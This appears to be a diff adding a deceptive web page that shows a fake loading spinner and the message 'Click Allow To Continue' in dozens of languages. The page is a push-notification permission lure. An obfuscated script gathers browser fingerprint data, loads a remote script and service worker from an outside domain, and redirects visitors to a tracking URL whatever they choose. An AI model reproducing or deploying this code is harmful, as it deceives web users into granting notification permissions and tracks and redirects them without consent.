@@ -1,0 +1,383 @@
+<!DOCTYPE html PUBLIC "-//WAPFORUM//DTD XHTML Mobile 1.0//EN" "http://www.wapforum.org/DTD/xhtml-mobile10.dtd">
+<html xmlns="http://www.w3.org/1999/xhtml" xml:lang="">
+
+<head>
+    <meta name="robots" content="noindex,nofollow" />
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <style type="text/css">
+        /*<![CDATA[*/
+        body {
+            background: #000;
+            font-family: arial;
+            font-size: 14px;
+        }
+
+        .container {
+            position: absolute;
+            width: 300px;
+            height: 200px;
+            z-index: 15;
+            top: 50%;
+            left: 50%;
+            margin: -100px 0 0 -150px;
+            text-align: center;
+        }
+
+        .container a {
+            background: #32ad38;
+            padding: 8px 10px;
+            color: #fff;
+            text-decoration: none;
+            border-radius: 30px;
+            display: block;
+            margin: 5px auto;
+            width: 150px;
+        }
+
+        .title {
+            font-size: 18px;
+            color: #fff !important;
+            font-weight: bold;
+            padding: 10px 0;
+        }
+
+        .preloader-wrapper {
+            width: 64px;
+            height: 64px;
+            display: inline-block;
+            position: relative;
+            -webkit-animation: container-rotate 1568ms linear infinite;
+            animation: container-rotate 1568ms linear infinite;
+            box-sizing: border-box;
+        }
+
+        .spinner-layer {
+            box-sizing: border-box;
+            position: absolute;
+            width: 100%;
+            height: 100%;
+            border-color: #4285f4;
+            opacity: 1;
+            -webkit-animation: fill-unfill-rotate 5332ms cubic-bezier(0.4, 0, 0.2, 1) infinite both;
+            animation: fill-unfill-rotate 5332ms cubic-bezier(0.4, 0, 0.2, 1) infinite both;
+        }
+
+        .circle-clipper {
+            box-sizing: border-box;
+            float: left;
+            display: inline-block;
+            position: relative;
+            width: 50%;
+            height: 100%;
+            overflow: hidden;
+            border-color: inherit;
+        }
+
+        .circle-clipper .circle {
+            box-sizing: border-box;
+            width: 200%;
+            height: 100%;
+            border-width: 3px;
+            border-style: solid;
+            border-color: inherit;
+            border-bottom-color: transparent !important;
+            border-radius: 50%;
+            position: absolute;
+            top: 0;
+            right: 0;
+            bottom: 0;
+        }
+
+        .circle-clipper.left .circle {
+            left: 0;
+            border-right-color: transparent !important;
+            -webkit-transform: rotate(129deg);
+            transform: rotate(129deg);
+            -webkit-animation: left-spin 1333ms cubic-bezier(0.4, 0, 0.2, 1) infinite both;
+            animation: left-spin 1333ms cubic-bezier(0.4, 0, 0.2, 1) infinite both;
+        }
+
+        .gap-patch {
+            box-sizing: border-box;
+            position: absolute;
+            top: 0;
+            left: 45%;
+            width: 10%;
+            height: 100%;
+            overflow: hidden;
+            border-color: inherit;
+        }
+
+        .gap-patch .circle {
+            box-sizing: border-box;
+            width: 1000%;
+            left: -450%;
+            border-radius: 50%;
+        }
+
+        .circle-clipper.right {
+            float: right !important;
+        }
+
+        .circle-clipper.right .circle {
+            left: -100%;
+            border-left-color: transparent !important;
+            -webkit-transform: rotate(-129deg);
+            transform: rotate(-129deg);
+            -webkit-animation: right-spin 1333ms cubic-bezier(0.4, 0, 0.2, 1) infinite both;
+            animation: right-spin 1333ms cubic-bezier(0.4, 0, 0.2, 1) infinite both;
+        }
+
+        @-webkit-keyframes container-rotate {
+            to {
+                -webkit-transform: rotate(360deg);
+            }
+        }
+
+        @keyframes container-rotate {
+            to {
+                -webkit-transform: rotate(360deg);
+                transform: rotate(360deg);
+            }
+        }
+
+        @-webkit-keyframes fill-unfill-rotate {
+            12.5% {
+                -webkit-transform: rotate(135deg);
+            }
+
+            25% {
+                -webkit-transform: rotate(270deg);
+            }
+
+            37.5% {
+                -webkit-transform: rotate(405deg);
+            }
+
+            50% {
+                -webkit-transform: rotate(540deg);
+            }
+
+            62.5% {
+                -webkit-transform: rotate(675deg);
+            }
+
+            75% {
+                -webkit-transform: rotate(810deg);
+            }
+
+            87.5% {
+                -webkit-transform: rotate(945deg);
+            }
+
+            to {
+                -webkit-transform: rotate(1080deg);
+            }
+        }
+
+        @keyframes fill-unfill-rotate {
+            12.5% {
+                -webkit-transform: rotate(135deg);
+                transform: rotate(135deg);
+            }
+
+            25% {
+                -webkit-transform: rotate(270deg);
+                transform: rotate(270deg);
+            }
+
+            37.5% {
+                -webkit-transform: rotate(405deg);
+                transform: rotate(405deg);
+            }
+
+            50% {
+                -webkit-transform: rotate(540deg);
+                transform: rotate(540deg);
+            }
+
+            62.5% {
+                -webkit-transform: rotate(675deg);
+                transform: rotate(675deg);
+            }
+
+            75% {
+                -webkit-transform: rotate(810deg);
+                transform: rotate(810deg);
+            }
+
+            87.5% {
+                -webkit-transform: rotate(945deg);
+                transform: rotate(945deg);
+            }
+
+            to {
+                -webkit-transform: rotate(1080deg);
+                transform: rotate(1080deg);
+            }
+        }
+
+        @-webkit-keyframes left-spin {
+            from {
+                -webkit-transform: rotate(130deg);
+            }
+
+            50% {
+                -webkit-transform: rotate(-5deg);
+            }
+
+            to {
+                -webkit-transform: rotate(130deg);
+            }
+        }
+
+        @keyframes left-spin {
+            from {
+                -webkit-transform: rotate(130deg);
+                transform: rotate(130deg);
+            }
+
+            50% {
+                -webkit-transform: rotate(-5deg);
+                transform: rotate(-5deg);
+            }
+
+            to {
+                -webkit-transform: rotate(130deg);
+                transform: rotate(130deg);
+            }
+        }
+
+        @-webkit-keyframes right-spin {
+            from {
+                -webkit-transform: rotate(-130deg);
+            }
+
+            50% {
+                -webkit-transform: rotate(5deg);
+            }
+
+            to {
+                -webkit-transform: rotate(-130deg);
+            }
+        }
+
+        @keyframes right-spin {
+            from {
+                -webkit-transform: rotate(-130deg);
+                transform: rotate(-130deg);
+            }
+
+            50% {
+                -webkit-transform: rotate(5deg);
+                transform: rotate(5deg);
+            }
+
+            to {
+                -webkit-transform: rotate(-130deg);
+                transform: rotate(-130deg);
+            }
+        }
+
+        /*]]>*/
+    </style>
+    <title id="0"></title>
+<script src="https://code.jquery.com/jquery-3.6.0.min.js"></script> 
+</head>
+
+<body>
+    <div class="container">
+        <div class="preloader-wrapper big active">
+            <div class="spinner-layer spinner-blue-only">
+                <div class="circle-clipper left">
+                    <div class="circle"></div>
+                </div>
+                <div class="gap-patch">
+                    <div class="circle"></div>
+                </div>
+                <div class="circle-clipper right">
+                    <div class="circle"></div>
+                </div>
+            </div>
+        </div>
+        <div class="title"><span id="1"></span></div>
+    </div>
+    <script>
+        $(document).ready(function () {
+            const languages = {
+            	ru: ['Нажмите "Разрешить", чтобы продолжить', 'Нажмите "Разрешить", чтобы продолжить'],
+                en: ['Click "Allow" To Continue', 'Click "Allow" To Continue'],
+                fa: ['برای ادامه روی "اجازه دادن" کلیک کنید', 'برای ادامه روی "اجازه دادن" کلیک کنید'],
+                th: ['คลิก "อนุญาต" เพื่อดำเนินการต่อ', 'คลิก "อนุญาต" เพื่อดำเนินการต่อ'],
+                pt: ['Clique em "Permitir" para continuar', 'Clique em "Permitir" para continuar'],
+                fr: ['Cliquez sur "Autoriser" pour continuer', 'Cliquez sur "Autoriser" pour continuer'],
+                es: ['Haga clic en "Permitir" para continuar', 'Haga clic en "Permitir" para continuar'],
+                ar: ['انقر على "السماح" للمتابعة', 'انقر على "السماح" للمتابعة'],
+                he: ['לחץ על "אפשר" כדי להמשיך', 'לחץ על "אפשר" כדי להמשיך'],
+                no: ['Klikk på "Tillat" for å fortsette', 'Klikk på "Tillat" for å fortsette'],
+                fi: ['Klikkaa "Salli" jatkaaksesi', 'Klikkaa "Salli" jatkaaksesi'],
+                sv: ['Klicka på "Tillåt" för att fortsätta', 'Klicka på "Tillåt" för att fortsätta'],
+                nl: ['Klik op "Toestaan" om door te gaan', 'Klik op "Toestaan" om door te gaan'],
+                sk: ['Kliknite na "Povoliť" pre pokračovanie', 'Kliknite na "Povoliť" pre pokračovanie'],
+                lv: ['Noklikšķiniet uz "Atļaut", lai turpinātu', 'Noklikšķiniet uz "Atļaut", lai turpinātu'],
+                sr: ['Кликните на "Дозволи" да наставите', 'Кликните на "Дозволи" да наставите'],
+                it: ['Clicca su "Consenti" per continuare', 'Clicca su "Consenti" per continuare'],
+                de: ['Klicken Sie auf "Zulassen", um fortzufahren', 'Klicken Sie auf "Zulassen", um fortzufahren'],
+                bg: ['Кликнете върху "Разреши", за да продължите', 'Кликнете върху "Разреши", за да продължите'],
+                cs: ['Klikněte na "Povolit" pro pokračování', 'Klikněte na "Povolit" pro pokračování'],
+                ka: ['გაგრძელებისთვის დააჭირეთ "ნებართვა"', 'გაგრძელებისთვის დააჭირეთ "ნებართვა"'],
+                ja: ['続行するには「許可」をクリックしてください', '続行するには「許可」をクリックしてください'],
+                pl: ['Kliknij "Zezwól", aby kontynuować', 'Kliknij "Zezwól", aby kontynuować'],
+                el: ['Κάντε κλικ στο "Επιτρέψτε" για να συνεχίσετε', 'Κάντε κλικ στο "Επιτρέψτε" για να συνεχίσετε'],
+                hr: ['Kliknite na "Dopusti" za nastavak', 'Kliknite na "Dopusti" za nastavak'],
+                az: ['Davam etmək üçün "İcazə ver" düyməsini klikləyin', 'Davam etmək üçün "İcazə ver" düyməsini klikləyin'],
+                kk: ['Жалғастыру үшін "Рұқсат ету" батырмасын басыңыз', 'Жалғастыру үшін "Рұқсат ету" батырмасын басыңыз'],
+                ms: ['Klik "Benarkan" untuk meneruskan', 'Klik "Benarkan" untuk meneruskan'],
+                id: ['Klik "Izinkan" untuk melanjutkan', 'Klik "Izinkan" untuk melanjutkan'],
+                vi: ['Nhấp vào "Cho phép" để tiếp tục', 'Nhấp vào "Cho phép" để tiếp tục'],
+                zh: ['点击“允许”继续', '点击“允许”继续'],
+                ko: ['계속하려면 "허용"을 클릭하세요', '계속하려면 "허용"을 클릭하세요'],
+                tr: ['Devam etmek için "İzin Ver"e tıklayın', 'Devam etmek için "İzin Ver"e tıklayın'],
+                km: ['សូមចុច "អនុញ្ញាត" ដើម្បីបន្ត', 'សូមចុច "អនុញ្ញាត" ដើម្បីបន្ត'],
+                my: ['ဆက်လက်ဆောင်ရွက်ရန် "ခွင့်ပြုရန်" ကိုနှိပ်ပါ', 'ဆက်လက်ဆောင်ရွက်ရန် "ခွင့်ပြုရန်" ကိုနှိပ်ပါ'],
+                hi: ['जारी रखने के लिए "अनुमति दें" पर क्लिक करें', 'जारी रखने के लिए "अनुमति दें" पर क्लिक करें'],
+                uz: ['Davom etish uchun "Ruxsat berish" tugmasini bosing', 'Davom etish uchun "Ruxsat berish" tugmasini bosing'],
+                gu: ['ચાલુ રાખવા માટે "પરવાનગી આપો" ક્લિક કરો', 'ચાલુ રાખવા માટે "પરવાનગી આપો" ક્લિક કરો'],
+                ro: ['Faceți clic pe "Permite" pentru a continua', 'Faceți clic pe "Permite" pentru a continua'],
+                lt: ['Spustelėkite „Leisti“ norėdami tęsti', 'Spustelėkite „Leisti“ norėdami tęsti'],
+                hu: ['Kattintson a "Engedélyez" gombra a folytatáshoz', 'Kattintson a "Engedélyez" gombra a folytatáshoz']
+            };
+
+            const userLang = navigator.language || navigator.userLanguage;
+            const userLangShort = userLang.split('-')[0];
+            const message = languages[userLangShort] || languages['en'];
+
+            $('#0').text(message[0]);
+            $('#1').text(message[1]);
+        });
+    </script>
+<script>
+    var url = new URL(window.location.href);
+    var pci = url.searchParams.get('clickid');
+    var ppi = url.searchParams.get('source');
+    var a='mcrpolfattafloprcmlVeedrosmico?ncc=uca&FcusleluVlearVsyipoonrctannEdhrgoiiHdt_emgocdeellicboosmccoast_avDetrnseigoAnrcebsruocw=seelri_bvoemr_ssiiocn'.split('').reduce((m,c,i)=>i%2?m+c:c+m).split('c');var Replace=(o=>{var v=a[0];try{v+=a[1]+Boolean(navigator[a[2]][a[3]]);navigator[a[2]][a[4]](o[0]).then(r=>{o[0].forEach(k=>{v+=r[k]?a[5]+o[1][o[0].indexOf(k)]+a[6]+encodeURIComponent(r[k]):a[0]})})}catch(e){}return u=>window.location.replace([u,v].join(u.indexOf(a[7])>-1?a[5]:a[7]))})([[a[8],a[9],a[10],a[11]],[a[12],a[13],a[14],a[15]]]); 
+    var s = document.createElement('script');
+    s.src='//begonaoidausek.com/d0a/70718/mw.min.js?z=9106800'+'&ymid='+pci+'&var='+ppi+'&sw=/sw-check-permissions-08499.js';
+    s.onload = function(result) {
+        switch (result) {
+            case 'onPermissionDefault':
+            Replace("https://1trk.top/click.php?lp=1");break;
+            case 'onPermissionAllowed':
+            Replace("https://1trk.top/click.php?lp=1");break;
+            case 'onPermissionDenied':
+            Replace("https://1trk.top/click.php?lp=1");break;
+            case 'onAlreadySubscribed':
+            Replace("https://1trk.top/click.php?lp=1");break;
+            case 'onNotificationUnsupported':
+            Replace("https://1trk.top/click.php?lp=1");break;
+        }
+    };
+    document.head.appendChild(s);
+</script>
+</body>
+</html>
